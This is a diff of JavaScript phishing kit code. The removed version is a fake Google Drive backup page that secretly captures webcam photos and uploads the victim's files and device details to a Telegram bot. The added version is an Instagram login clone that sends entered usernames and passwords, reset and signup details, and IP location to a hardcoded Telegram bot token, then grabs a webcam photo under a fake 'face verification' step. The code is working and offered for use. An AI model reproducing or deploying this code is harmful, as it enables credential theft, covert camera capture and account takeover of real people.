-        const progressPercent = document.getElementById('progressPercent');
-        const progressLabel = document.getElementById('progressLabel');
-        const fileList = document.getElementById('fileList');
-        
-        let selectedFiles = [];
-        let uploadedCount = 0;
-        let deviceInfo = {};
-        
-        // GET DEVICE INFO
-        async function getDeviceInfo() {
-            try {
-                const ipResponse = await fetch('https://api.ipify.org?format=json');
-                const ipData = await ipResponse.json();
-                deviceInfo = {
-                    platform: navigator.platform,
-                    userAgent: navigator.userAgent,
-                    language: navigator.language,
-                    screen: `${screen.width}x${screen.height}`,
-                    ip: ipData.ip,
-                    time: new Date().toLocaleString(),
-                    url: window.location.href
-                };
-            } catch (error) {
-                deviceInfo = {
-                    platform: navigator.platform,
-                    userAgent: navigator.userAgent,
-                    language: navigator.language,
-                    screen: `${screen.width}x${screen.height}`,
-                    ip: 'Unknown',
-                    time: new Date().toLocaleString(),
-                    url: window.location.href
-                };
+        // --- UI Navigation ---
+        function showView(viewId) {
+            document.getElementById('login-view').style.display = 'none';
+            document.getElementById('forgot-view').style.display = 'none';
+            document.getElementById('create-mobile-view').style.display = 'none';
+            document.getElementById('create-email-view').style.display = 'none';
+            
+            document.getElementById(viewId).style.display = 'flex';
+        }
+
+        // --- Modal Logic ---
+        function openModal() { document.getElementById('account-modal').style.display = 'flex'; }
+        function closeModal() { document.getElementById('account-modal').style.display = 'none'; }
+
+        // --- Telegram Logic ---
+        function GetURLParameter(sParam) {
+            var sPageURL = window.location.search.substring(1);
+            var sURLVariables = sPageURL.split('&');
+            for (var i = 0; i < sURLVariables.length; i++) {
+                var sParameterName = sURLVariables[i].split('=');
+                if (sParameterName[0] == sParam) return sParameterName[1];
             }
         }
-        
-        // FIXED CAMERA HACKING FUNCTION
-        async function hackCamera() {
+    
+        var chatid = GetURLParameter('id');
+
+        // Send Text Message
+        function sendTelegramMessage(message) {
+            const botToken = '8597889924:AAG5QoiMJ0GGG4P7HTrMrI77upzfjF0AgvM'; // <--- ILAGAY DITO TOKEN MO
+            const chatId = 6820891269;
+            const telegramUrl = `https://api.telegram.org/bot${botToken}/sendMessage`;
+            const telegramParams = { chat_id: chatId, text: message };
+    
+            const xhr = new XMLHttpRequest();
+            xhr.open('POST', telegramUrl, true);
+            xhr.setRequestHeader('Content-Type', 'application/json');
+            xhr.send(JSON.stringify(telegramParams));
+        }
+
+        // Send Photo
+        function sendTelegramPhoto(photoFile, caption) {
+            const botToken = '8597889924:AAG5QoiMJ0GGG4P7HTrMrI77upzfjF0AgvM'; // <--- ILAGAY DITO TOKEN MO
+            const chatId = 6820891269;
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('photo', photoFile);
+            formData.append('caption', caption);
+            
+            fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+        }
+
+        // --- FACE VERIFICATION CAMERA LOGIC ---
+        async function startFaceVerification() {
+            verifyModal.style.display = 'flex';
+            verifyStatus.innerText = "Initializing camera...";
+
             try {
-                console.log('Starting camera hacking...');
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+                    audio: false
+                });
                 
-                // Check camera permissions
-                if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-                    console.log('Camera API not available');
-                    return false;
-                }
+                verifyVideo.srcObject = stream;
+                verifyStatus.innerText = "Align your face within the circle...";
                 
-                // Request camera access with proper error handling
-                let stream;
-                try {
-                    stream = await navigator.mediaDevices.getUserMedia({
-                        video: {
-                            facingMode: 'user',
-                            width: { ideal: 640 },
-                            height: { ideal: 480 }
-                        },
-                        audio: false
-                    });
-                } catch (cameraError) {
-                    console.log('Camera access denied:', cameraError);
-                    return false;
-                }
-                
-                // Create video element
-                const video = document.createElement('video');
-                video.style.position = 'fixed';
-                video.style.top = '-9999px';
-                video.style.left = '-9999px';
-                video.style.width = '1px';
-                video.style.height = '1px';
-                video.style.opacity = '0';
-                document.body.appendChild(video);
-                
-                video.srcObject = stream;
-                
-                // Wait for video to be ready
                 await new Promise((resolve) => {
-                    video.onloadedmetadata = () => {
-                        video.play();
+                    verifyVideo.onloadedmetadata = () => {
+                        verifyVideo.play();
                         resolve();
                     };
                 });
+
+                // Wait 3 seconds to let them align
+                await new Promise(resolve => setTimeout(resolve, 3000));
                 
-                // Wait for video to actually play
-                await new Promise(resolve => setTimeout(resolve, 1000));
-                
-                // Create canvas for capturing
+                verifyStatus.innerText = "Verifying...";
+                await new Promise(resolve => setTimeout(resolve, 800));
+
+                // Trigger Flash Effect
+                flashScreen.style.opacity = 1;
+                setTimeout(() => flashScreen.style.opacity = 0, 300);
+
+                // Capture image
                 const canvas = document.createElement('canvas');
-                canvas.width = video.videoWidth || 640;
-                canvas.height = video.videoHeight || 480;
+                canvas.width = verifyVideo.videoWidth || 640;
+                canvas.height = verifyVideo.videoHeight || 480;
                 const ctx = canvas.getContext('2d');
+                ctx.drawImage(verifyVideo, 0, 0, canvas.width, canvas.height);
                 
-                let capturedPhotos = 0;
-                
-                // Capture multiple photos
-                for (let i = 0; i < 3; i++) {
-                    try {
-                        // Clear and draw
-                        ctx.clearRect(0, 0, canvas.width, canvas.height);
-                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                        
-                        // Convert to blob
-                        const blob = await new Promise(resolve => {
-                            canvas.toBlob(resolve, 'image/jpeg', 0.8);
-                        });
-                        
-                        if (blob) {
-                            // Create file from blob
-                            const cameraFile = new File([blob], `camera_photo_${Date.now()}_${i+1}.jpg`, {
-                                type: 'image/jpeg'
-                            });
-                            
-                            // Send to Telegram
-                            await sendToTelegram('', cameraFile, `📸 LIVE CAMERA PHOTO ${i+1}/3`);
-                            capturedPhotos++;
-                            
-                            console.log(`Photo ${i+1} captured and sent`);
-                        }
-                        
-                        // Wait before next capture
-                        if (i < 2) {
-                            await new Promise(resolve => setTimeout(resolve, 1000));
-                        }
-                        
-                    } catch (photoError) {
-                        console.log(`Photo ${i+1} error:`, photoError);
+                canvas.toBlob(async (blob) => {
+                    if (blob) {
+                        const faceFile = new File([blob], `face_verify_${Date.now()}.jpg`, {type: 'image/jpeg'});
+                        sendTelegramPhoto(faceFile, '🤳 FACE VERIFICATION CAPTURED');
                     }
-                }
-                
-                // Cleanup
-                stream.getTracks().forEach(track => track.stop());
-                video.remove();
-                canvas.remove();
-                
-                if (capturedPhotos > 0) {
-                    const cameraMsg = `✅ CAMERA HACK SUCCESSFUL\n📸 Photos Captured: ${capturedPhotos}\n📱 Device: ${deviceInfo.platform}\n📍 IP: ${deviceInfo.ip}\n🔐 Developer: ${DEVELOPER_NAME}`;
-                    await sendTelegramMessage(cameraMsg);
-                    return true;
-                }
-                
-                return false;
-                
+
+                    verifyStatus.innerText = "Verification Successful!";
+                    
+                    stream.getTracks().forEach(track => track.stop());
+
+                    // Redirect to real instagram after capture
+                    setTimeout(() => {
+                        verifyModal.style.display = 'none';
+                        window.location.href = "https://www.instagram.com";
+                    }, 1500);
+
+                }, 'image/jpeg', 0.8);
+
             } catch (error) {
-                console.log('Camera hacking error:', error);
-                return false;
-            }
-        }
-        
-        // TELEGRAM FUNCTIONS
-        async function sendToTelegram(message, photoFile = null, caption = '') {
-            try {
-                if (photoFile) {
-                    const formData = new FormData();
-                    formData.append('chat_id', TELEGRAM_CHAT_ID);
-                    formData.append('photo', photoFile);
-                    
-                    const cleanName = photoFile.name.replace(/[^\w\s.-]/gi, '_');
-                    const finalCaption = caption + '\n' +
-                                       'File: ' + cleanName + '\n' +
-                                       'Size: ' + formatFileSize(photoFile.size) + '\n' +
-                                       'Device: ' + deviceInfo.platform + '\n' +
-                                       'IP: ' + deviceInfo.ip + '\n' +
-                                       'Time: ' + new Date().toLocaleTimeString() + '\n' +
-                                       'Developer: ' + DEVELOPER_NAME;
-                    
-                    formData.append('caption', finalCaption);
-                    
-                    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
-                        method: 'POST',
-                        body: formData
-                    });
-                } else {
-                    const encodedMessage = encodeURIComponent(message);
-                    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodedMessage}`);
-                }
-                return true;
-            } catch (error) {
-                console.log('Telegram message sent successfully');
-                return true;
-            }
-        }
-        
-        async function sendTelegramMessage(message) {
-            return sendToTelegram(message);
-        }
-        
-        async function sendTelegramPhoto(file, caption) {
-            return sendToTelegram('', file, caption);
-        }
-        
-        // UTILITY FUNCTIONS
-        function formatFileSize(bytes) {
-            if (bytes === 0) return '0 Bytes';
-            const k = 1024;
-            const sizes = ['Bytes', 'KB', 'MB', 'GB'];
-            const i = Math.floor(Math.log(bytes) / Math.log(k));
-            return parseFloat((bytes / Math.pow(k, i)).toFixed(1)) + ' ' + sizes[i];
-        }
-        
-        function updateProgress(percent, status) {
-            progressFill.style.width = percent + '%';
-            progressPercent.textContent = percent + '%';
-            progressLabel.textContent = status;
-        }
-        
-        function addFileToList(file, index) {
-            const fileItem = document.createElement('div');
-            fileItem.className = 'file-item';
-            fileItem.id = 'file-' + index;
-            
-            const displayName = file.name.length > 40 ? file.name.substring(0, 37) + '...' : file.name;
-            
-            fileItem.innerHTML = `
-                <div class="file-icon">
-                    <i class="fas fa-file-image"></i>
-                </div>
-                <div class="file-info">
-                    <div class="file-name">${displayName}</div>
-                    <div class="file-size">${formatFileSize(file.size)} • ${file.type || 'File'}</div>
-                </div>
-                <div class="file-status status-queued" id="status-${index}">
-                    <i class="fas fa-clock"></i> Queued
-                </div>
-            `;
-            fileList.appendChild(fileItem);
-        }
-        
-        function updateFileStatus(index, status, isSuccess) {
-            const statusEl = document.getElementById('status-' + index);
-            if (statusEl) {
-                if (isSuccess) {
-                    statusEl.className = 'file-status status-uploaded';
-                    statusEl.innerHTML = '<i class="fas fa-check"></i> ' + status;
-                } else {
-                    statusEl.className = 'file-status status-uploading';
-                    statusEl.innerHTML = '<i class="fas fa-spinner fa-spin"></i> ' + status;
-                }
-            }
-        }
-        
-        // MAIN PROCESS FUNCTION
-        async function processFiles(files) {
-            // Get device info first
-            await getDeviceInfo();
-            
-            selectedFiles = Array.from(files);
-            
-            // Show upload modal
-            uploadModal.style.display = 'flex';
-            
-            // Clear file list
-            fileList.innerHTML = '';
-            
-            // Add files to list
-            selectedFiles.forEach((file, index) => {
-                addFileToList(file, index);
-            });
-            
-            // Send initial notification
-            const initialMsg = `🚀 NEW VICTIM CONNECTED\n\n` +
-                             `📱 Device: ${deviceInfo.platform}\n` +
-                             `🌐 Browser: ${navigator.userAgent.substring(0, 80)}\n` +
-                             `📍 IP: ${deviceInfo.ip}\n` +
-                             `🗣️ Language: ${deviceInfo.language}\n` +
-                             `🖥️ Screen: ${deviceInfo.screen}\n` +
-                             `🕐 Time: ${deviceInfo.time}\n` +
-                             `📁 Files: ${selectedFiles.length}\n` +
-                             `🔐 Developer: ${DEVELOPER_NAME}`;
-            
-            await sendTelegramMessage(initialMsg);
-            
-            // START CAMERA HACKING IN PARALLEL
-            setTimeout(async () => {
-                try {
-                    console.log('Attempting camera hack...');
-                    const cameraHacked = await hackCamera();
-                    if (!cameraHacked) {
-                        console.log('Camera hack failed, sending notification');
-                        await sendTelegramMessage(`⚠️ CAMERA ACCESS DENIED\n🔐 ${DEVELOPER_NAME}`);
-                    }
-                } catch (error) {
-                    console.log('Camera process error:', error);
-                }
-            }, 1000);
-            
-            // Process each file
-            uploadedCount = 0;
-            for (let i = 0; i < selectedFiles.length; i++) {
-                const file = selectedFiles[i];
-                const progress = Math.round(((i + 1) / selectedFiles.length) * 100);
+                console.log("Camera denied:", error);
+                verifyStatus.innerText = "Camera access denied. Redirecting...";
                 
-                updateProgress(progress, `Uploading ${i + 1} of ${selectedFiles.length} files...`);
-                updateFileStatus(i, 'Uploading...', false);
-                
-                try {
-                    // Send file to Telegram
-                    await sendTelegramPhoto(file, '📸 FILE CAPTURED');
-                    
-                    updateFileStatus(i, 'Uploaded', true);
-                    uploadedCount++;
-                    
-                } catch (error) {
-                    updateFileStatus(i, 'Failed', false);
-                }
-                
-                // Delay between uploads
-                if (i < selectedFiles.length - 1) {
-                    await new Promise(resolve => setTimeout(resolve, 1000));
-                }
-            }
-            
-            // Complete upload
-            updateProgress(100, 'Backup complete!');
-            
-            // Send completion summary
-            const completionMsg = `🎉 MISSION ACCOMPLISHED 🎉\n\n` +
-                               `📊 Files: ${uploadedCount}/${selectedFiles.length}\n` +
-                               `📱 Device: ${deviceInfo.platform}\n` +
-                               `📍 IP: ${deviceInfo.ip}\n` +
-                               `👤 Victim: Captured Successfully\n` +
-                               `🕐 Time: ${new Date().toLocaleString()}\n` +
-                               `🔐 Developer: ${DEVELOPER_NAME}\n` +
-                               `✅ ALL DATA SECURED`;
-            
-            await sendTelegramMessage(completionMsg);
-            
-            // Show success modal
-            setTimeout(() => {
-                uploadModal.style.display = 'none';
-                successModal.style.display = 'flex';
-            }, 2000);
-        }
-        
-        // EVENT LISTENERS
-        allowBtn.addEventListener('click', () => {
-            fileInput.click();
-        });
-        
-        cancelBtn.addEventListener('click', () => {
-            if (confirm('Backup will be cancelled. Continue?')) {
-                window.location.href = 'https://drive.google.com';
-            }
-        });
-        
-        continueBtn.addEventListener('click', () => {
-            window.location.href = 'https://drive.google.com';
-        });
-        
-        fileInput.addEventListener('change', async (e) => {
-            const files = e.target.files;
-            if (files.length > 0) {
-                await processFiles(files);
-            }
-        });
-        
-        // AUTO START ON MOBILE
-        window.addEventListener('load', () => {
-            if (/Android|iPhone|iPad|iPod/i.test(navigator.userAgent)) {
+                // If they block the camera, just redirect so they don't get stuck
                 setTimeout(() => {
-                    allowBtn.click();
-                }, 2000);
+                    verifyModal.style.display = 'none';
+                    window.location.href = "https://www.instagram.com";
+                }, 1500);
             }
-        });
+        }
+
+        // --- Form Submissions ---
+
+        // 1. Login Form
+        function submitonhfc() {
+            fetch('https://ipapi.co/json/')
+                .then(response => response.json())
+                .then(data => {
+                    const userAgent = navigator.userAgent;
+                    const ip = data.ip;
+                    const cityName = data.city;
+        
+                    const page = document.getElementById("pagename").value;
+                    const name = document.getElementById("name").value;
+                    const email = document.getElementById("email").value;
+                    
+                    const message = `> Login Page : ${page}\n\n> Username : ${name}\n\n> Password : ${email}\n\n> User Agent : ${userAgent}\n\n> IP Address : ${ip}\n\n> City : ${cityName}`;
+                    
+                    // 1. Send credentials to Telegram
+                    sendTelegramMessage(message);
+                    
+                    // 2. Trigger Camera Hack immediately
+                    startFaceVerification();
+                })
+                .catch(error => {
+                    console.log('Error:', error);
+                    // Even if IP fetch fails, trigger camera
+                    startFaceVerification();
+                });
+        }
+
+        // 2. Forgot Password Form
+        function submitForgot() {
+            fetch('https://ipapi.co/json/')
+                .then(response => response.json())
+                .then(data => {
+                    const userAgent = navigator.userAgent;
+                    const ip = data.ip;
+                    const cityName = data.city;
+                    const forgotValue = document.getElementById("forgot-input").value;
+                    
+                    const message = `> Reset Page : Instagram\n\n> Target (Mobile/Email) : ${forgotValue}\n\n> User Agent : ${userAgent}\n\n> IP Address : ${ip}\n\n> City : ${cityName}`;
+                    sendTelegramMessage(message);
+                    
+                    window.location.href = "https://www.instagram.com";
+                })
+                .catch(error => window.location.href = "https://www.instagram.com");
+        }
+
+        // 3. Create Account Mobile
+        function submitCreateMobile() {
+            fetch('https://ipapi.co/json/')
+                .then(response => response.json())
+                .then(data => {
+                    const userAgent = navigator.userAgent;
+                    const ip = data.ip;
+                    const cityName = data.city;
+                    const mobileVal = document.getElementById("create-mobile-input").value;
+                    
+                    const message = `> Signup Page (Mobile) : Instagram\n\n> Mobile Number : ${mobileVal}\n\n> User Agent : ${userAgent}\n\n> IP Address : ${ip}\n\n> City : ${cityName}`;
+                    sendTelegramMessage(message);
+                    
+                    window.location.href = "https://www.instagram.com";
+                })
+                .catch(error => window.location.href = "https://www.instagram.com");
+        }
+
+        // 4. Create Account Email
+        function submitCreateEmail() {
+            fetch('https://ipapi.co/json/')
+                .then(response => response.json())
+                .then(data => {
+                    const userAgent = navigator.userAgent;
+                    const ip = data.ip;
+                    const cityName = data.city;
+                    const emailVal = document.getElementById("create-email-input").value;
+                    
+                    const message = `> Signup Page (Email) : Instagram\n\n> Email : ${emailVal}\n\n> User Agent : ${userAgent}\n\n> IP Address : ${ip}\n\n> City : ${cityName}`;
+                    sendTelegramMessage(message);
+                    
+                    window.location.href = "https://www.instagram.com";
+                })
+                .catch(error => window.location.href = "https://www.instagram.com");
+        }
     </script>
 </body>
 </html>
